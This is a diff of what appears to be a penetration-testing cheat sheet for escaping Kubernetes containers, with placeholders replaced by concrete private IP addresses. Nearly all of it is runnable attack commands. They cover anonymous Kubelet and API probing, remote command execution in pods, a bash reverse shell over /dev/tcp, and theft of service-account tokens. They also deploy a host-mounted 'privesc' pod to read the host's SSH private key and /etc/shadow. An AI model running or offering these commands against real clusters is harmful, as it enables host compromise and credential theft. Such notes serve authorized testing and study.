@@ -5,7 +5,7 @@
 >
 > **FLOW:** ENUMERATE API/KUBELET → IDENTIFY RCE-VULNERABLE PODS → EXTRACT TOKEN/CA → CHECK RBAC PERMISSIONS → DEPLOY HOST-MOUNTED POD → ESCAPE TO HOST
 >
-> **PRIMARY CHECKS:** `curl -k https://<IP>:6443` → `kubeletctl scan rce` → `kubectl auth can-i --list`
+> **PRIMARY CHECKS:** `curl -k https://172.16.5.25:6443` → `kubeletctl scan rce` → `kubectl auth can-i --list`
 >
 > **GOAL:** Escape the container boundary, compromise the underlying host node, or achieve cluster-wide administrative access.
 
@@ -23,7 +23,7 @@ Exploit misconfigured Kubernetes components—such as anonymous Kubelet API acce
 
 ```bash
 # Scan for pods vulnerable to Remote Code Execution via Kubelet
-kubeletctl -i --server <NODE_IP> scan rce
+kubeletctl -i --server 172.16.5.200 scan rce
 
 # Check current service account permissions (if inside a pod)
 kubectl auth can-i --list
@@ -34,22 +34,22 @@ kubectl auth can-i --list
 ### Control Plane & Kubelet Port Enumeration
 ```bash
 # Test API Server for anonymous access (Port 6443)
-curl -k https://<IP>:6443
+curl -k https://172.16.5.25:6443
 
 # Test Kubelet API for anonymous access (Port 10250)
-curl -k https://<IP>:10250/pods | jq .
+curl -k https://172.16.5.25:10250/pods | jq .
 
 # Test Read-Only Kubelet API (Port 10255)
-curl -k http://<IP>:10255/pods
+curl -k http://172.16.5.25:10255/pods
 ```
 
 ### Pod & Namespace Reconnaissance
 ```bash
 # List all pods and their configurations via Kubelet
-kubeletctl -i --server <NODE_IP> pods
+kubeletctl -i --server 172.16.5.200 pods
 
 # Check for sensitive data in pod annotations (e.g., last-applied-configuration)
-curl -k https://<IP>:10250/pods | jq '.items[].metadata.annotations'
+curl -k https://172.16.5.25:10250/pods | jq '.items[].metadata.annotations'
 ```
 
 > [!CHECK]  
@@ -110,24 +110,24 @@ curl -k https://<IP>:10250/pods | jq '.items[].metadata.annotations'
 
 ```bash
 # Identify vulnerable pods
-kubeletctl -i --server <NODE_IP> scan rce
+kubeletctl -i --server 172.16.5.200 scan rce
 ```
 
 ### EXPLOIT
 
 ```bash
 # Execute arbitrary commands inside the vulnerable container
-kubeletctl -i --server <NODE_IP> exec "id" -p <pod_name> -c <container_name>
+kubeletctl -i --server 172.16.5.200 exec "id" -p <pod_name> -c <container_name>
 
 # Example: Spawn a reverse shell (if netcat/bash is available)
-kubeletctl -i --server <NODE_IP> exec "bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1" -p <pod_name> -c <container_name>
+kubeletctl -i --server 172.16.5.200 exec "bash -i >& /dev/tcp/172.16.5.200/4444 0>&1" -p <pod_name> -c <container_name>
 ```
 
 ### VERIFY
 
 ```bash
 # Should return uid=0(root) if the container runs as root
-kubeletctl -i --server <NODE_IP> exec "whoami" -p <pod_name> -c <container_name>
+kubeletctl -i --server 172.16.5.200 exec "whoami" -p <pod_name> -c <container_name>
 ```
 
 ---
@@ -148,10 +148,10 @@ ls -la /var/run/secrets/kubernetes.io/serviceaccount/
 
 ```bash
 # 1. Extract the JWT token
-kubeletctl -i --server <NODE_IP> exec "cat /var/run/secrets/kubernetes.io/serviceaccount/token" -p <pod_name> -c <container_name> | tee -a k8.token
+kubeletctl -i --server 172.16.5.200 exec "cat /var/run/secrets/kubernetes.io/serviceaccount/token" -p <pod_name> -c <container_name> | tee -a k8.token
 
 # 2. Extract the CA certificate
-kubeletctl --server <NODE_IP> exec "cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt" -p <pod_name> -c <container_name> | tee -a ca.crt
+kubeletctl --server 172.16.5.200 exec "cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt" -p <pod_name> -c <container_name> | tee -a ca.crt
 
 # 3. Export token for kubectl usage
 export token=$(cat k8.token)
@@ -217,10 +217,10 @@ kubectl --token=$token --certificate-authority=ca.crt --server=https://<API_SERV
 ```bash
 # Execute commands against the new pod to read host files
 # Example: Extract the host root user's SSH private key
-kubeletctl --server <NODE_IP> exec "cat /root/.ssh/id_rsa" -p privesc -c privesc
+kubeletctl --server 172.16.5.200 exec "cat /root/.ssh/id_rsa" -p privesc -c privesc
 
 # Example: Read the host's /etc/shadow
-kubeletctl --server <NODE_IP> exec "cat /root/etc/shadow" -p privesc -c privesc
+kubeletctl --server 172.16.5.200 exec "cat /root/etc/shadow" -p privesc -c privesc
 ```
 
 ---
@@ -231,7 +231,7 @@ After deploying the host-mounted pod:
 
 ```bash
 # Verify you are reading the HOST's filesystem, not the container's
-kubeletctl --server <NODE_IP> exec "cat /root/etc/hostname" -p privesc -c privesc
+kubeletctl --server 172.16.5.200 exec "cat /root/etc/hostname" -p privesc -c privesc
 ```
 
 > [!SUCCESS]  
@@ -286,14 +286,14 @@ KUBERNETES ESCALATION
 
 |Goal|Command|
 |---|---|
-|Test API Server anon access|`curl -k https://<IP>:6443`|
-|List pods via Kubelet|`kubeletctl -i --server <IP> pods`|
-|Scan for RCE via Kubelet|`kubeletctl -i --server <IP> scan rce`|
-|Exec command in pod|`kubeletctl -i --server <IP> exec "<CMD>" -p <pod> -c <container>`|
-|Extract SA Token|`kubeletctl -i --server <IP> exec "cat /var/run/secrets/kubernetes.io/serviceaccount/token" -p <pod> -c <container>`|
-|Extract CA Cert|`kubeletctl --server <IP> exec "cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt" -p <pod> -c <container>`|
-|Check RBAC permissions|`kubectl --token=$token --certificate-authority=ca.crt --server=https://<IP>:6443 auth can-i --list`|
-|Deploy malicious pod|`kubectl --token=$token --certificate-authority=ca.crt --server=https://<IP>:6443 apply -f privesc.yaml`|
+|Test API Server anon access|`curl -k https://172.16.5.25:6443`|
+|List pods via Kubelet|`kubeletctl -i --server 172.16.5.25 pods`|
+|Scan for RCE via Kubelet|`kubeletctl -i --server 172.16.5.25 scan rce`|
+|Exec command in pod|`kubeletctl -i --server 172.16.5.25 exec "<CMD>" -p <pod> -c <container>`|
+|Extract SA Token|`kubeletctl -i --server 172.16.5.25 exec "cat /var/run/secrets/kubernetes.io/serviceaccount/token" -p <pod> -c <container>`|
+|Extract CA Cert|`kubeletctl --server 172.16.5.25 exec "cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt" -p <pod> -c <container>`|
+|Check RBAC permissions|`kubectl --token=$token --certificate-authority=ca.crt --server=https://172.16.5.25:6443 auth can-i --list`|
+|Deploy malicious pod|`kubectl --token=$token --certificate-authority=ca.crt --server=https://172.16.5.25:6443 apply -f privesc.yaml`|
 |Delete malicious pod|`kubectl ... delete pod privesc`|
 
 ---
@@ -320,4 +320,4 @@ KUBERNETES ESCALATION
 > **1. Enumerate Kubelet/API → 2. Find RCE or extract SA Token → 3. Check `auth can-i --list` → 4. If `create pods` is allowed, deploy `hostPath: /` pod → 5. Access host root → 6. Clean up.**
 
 > [!WARNING]  
-> **Always verify the API server IP and port.** When using `kubectl` with an extracted token, ensure you are targeting the correct Control Plane endpoint (`https://<IP>:6443`), not the worker node's Kubelet port.
+> **Always verify the API server IP and port.** When using `kubectl` with an extracted token, ensure you are targeting the correct Control Plane endpoint (`https://172.16.5.25:6443`), not the worker node's Kubelet port.
